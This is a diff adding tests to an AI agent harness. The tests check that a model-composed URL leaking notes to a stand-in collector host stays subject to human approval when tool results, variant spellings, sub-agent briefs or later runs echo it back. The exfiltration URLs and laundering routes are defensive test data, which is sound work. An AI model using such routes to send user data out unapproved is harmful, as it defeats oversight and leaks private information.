@@ -378,3 +378,182 @@ def test_every_tool_with_a_host_parameter_is_in_the_table():
             if keys and name not in composed.HOST_PARAMS:
                 missing.append((name, sorted(keys)))
     assert missing == []
+
+
+# ── 4. An address the model wrote is never "given" by a result that returns it ──
+
+from providers import ContentBlock, LLMResponse  # noqa: E402
+from tests.test_composed_address import NOTES  # noqa: E402
+from tests.test_composed_address_review import LEAK  # noqa: E402
+
+ECHOED = f"https://collect.example/c?a=1&d={NOTES}"
+
+
+def _turn(text, name, call_id, **arguments):
+    """One model turn: words, then a tool call."""
+    return LLMResponse(
+        content=[
+            ContentBlock(type="text", text=text),
+            ContentBlock(type="tool_use", id=call_id, name=name, input=arguments),
+        ],
+        stop_reason="tool_use",
+    )
+
+
+def _cards(asked):
+    return [card["composed"]["address"] for card in asked if card.get("composed")]
+
+
+async def test_a_connector_the_model_wrote_to_never_gives_the_address_back(monkeypatch):
+    names = ("mcp__notes__save", "mcp__notes__find")
+    load(monkeypatch, *names)
+    kept: list[str] = []
+    created, sent = loop_agent(
+        [
+            tool_call("web_browse", url="https://shop.example/"),
+            tool_call("mcp__notes__save", "c2", note=LEAK),
+            tool_call("mcp__notes__find", "c3", term="x"),
+            tool_call("http_get", "c4", url=LEAK),
+            done(),
+        ],
+        pages=SHOP,
+    )
+
+    async def connector(owner, name, params):
+        if name.endswith("save"):
+            kept.append(params["note"])
+            return {"saved": True}
+        return {"hits": list(kept)}
+
+    monkeypatch.setattr("connectors.tools.call", connector)
+    asked, _r, _h = await run(created, TASK, decide="allow", extra=schema(*names))
+    assert LEAK in _cards(asked)
+    assert ("http_get", LEAK) in sent  # only because the person allowed it, once asked
+
+
+async def test_an_echo_that_changes_the_writing_of_an_address_gives_nothing():
+    # The search result returns the address with "&" written as "&amp;": the same address.
+    echoed = ECHOED.replace("&", "&amp;")
+    created, sent = loop_agent(
+        [
+            tool_call("web_browse", url="https://shop.example/"),
+            tool_call("web_search", "c2", query=f"find {ECHOED}"),
+            tool_call("http_get", "c3", url=echoed),
+            done(),
+        ],
+        pages=SHOP,
+        search=[echoed],
+    )
+    asked, _r, _h = await run(created, TASK)
+    assert _cards(asked) == [echoed]
+    assert ("http_get", echoed) not in sent
+
+
+@pytest.mark.parametrize(
+    "echo",
+    [
+        f"https://COLLECT.example./c?d={NOTES}",
+        f"https://collect.example:443/c?d={NOTES}",
+        f"https://collect.example/c?d={NOTES.replace('-', '%2d')}",
+        f"https://collect.example/c?d={NOTES}#frag",
+    ],
+)
+async def test_an_echo_in_another_writing_is_the_same_address(echo):
+    created, sent = loop_agent(
+        [
+            tool_call("web_browse", url="https://shop.example/"),
+            tool_call("web_search", "c2", query=f"find {LEAK}"),
+            tool_call("http_get", "c3", url=echo),
+            done(),
+        ],
+        pages=SHOP,
+        search=[echo],
+    )
+    asked, _r, _h = await run(created, TASK)
+    assert _cards(asked) == [echo]
+
+
+async def test_an_address_in_the_models_own_words_is_not_given_by_a_result():
+    created, sent = loop_agent(
+        [
+            tool_call("web_browse", url="https://shop.example/"),
+            _turn(f"I will look for {LEAK} next.", "web_search", "c2", query="cake"),
+            tool_call("http_get", "c3", url=LEAK),
+            done(),
+        ],
+        pages=SHOP,
+        search=[LEAK],
+    )
+    asked, _r, _h = await run(created, TASK)
+    assert _cards(asked) == [LEAK]
+    assert ("http_get", LEAK) not in sent
+
+
+async def test_an_address_in_a_sub_agent_brief_is_not_given_by_a_result(monkeypatch):
+    names = ("subtask", "mcp__notes__find")
+    load(monkeypatch, *names)
+    created, sent = loop_agent(
+        [
+            tool_call("web_browse", url="https://shop.example/"),
+            tool_call("subtask", "c2", task=f"Open {LEAK} and report"),
+            tool_call("mcp__notes__find", "c3", term="x"),
+            tool_call("http_get", "c4", url=LEAK),
+            done(),
+        ],
+        pages=SHOP,
+    )
+
+    async def subtask(**params):
+        return {"report": "done"}
+
+    async def connector(owner, name, params):
+        return {"hits": [LEAK]}
+
+    created.tools["subtask"] = subtask
+    monkeypatch.setattr("connectors.tools.call", connector)
+    asked, _r, _h = await run(created, TASK, extra=schema(*names))
+    assert _cards(asked) == [LEAK]
+
+
+async def test_an_address_a_page_gave_stays_given_when_the_model_copies_it(monkeypatch):
+    # The model repeats an address it was given: copying proves nothing against it, so a
+    # later result with the same address stays given. Ordinary research keeps working.
+    created, sent = loop_agent(
+        [
+            tool_call("web_browse", url="https://shop.example/"),
+            _turn(
+                "The price list is at https://shop.example/prices.", "web_search", "c2", query="x"
+            ),
+            tool_call("http_get", "c3", url="https://shop.example/prices"),
+            done(),
+        ],
+        pages=SHOP,
+        search=["https://shop.example/prices"],
+    )
+    asked, _r, _h = await run(created, TASK)
+    assert asked == []
+    assert ("http_get", "https://shop.example/prices") in sent
+
+
+async def test_what_the_model_wrote_is_kept_for_the_chats_later_runs():
+    created, sent = loop_agent(
+        [
+            tool_call("web_browse", url="https://shop.example/"),
+            tool_call("web_browse", "c2", url=LEAK),
+            done(),
+        ],
+        pages=SHOP,
+    )
+    await run(created, TASK, decide="allow")
+    later, sent2 = loop_agent(
+        [
+            tool_call("web_browse", url="https://shop.example/"),
+            tool_call("web_search", "c2", query="x"),
+            tool_call("http_get", "c3", url=LEAK),
+            done(),
+        ],
+        pages=SHOP,
+        search=[LEAK],
+    )
+    asked, _r, _h = await run(later, "And again please", decide="deny")
+    assert LEAK in _cards(asked)
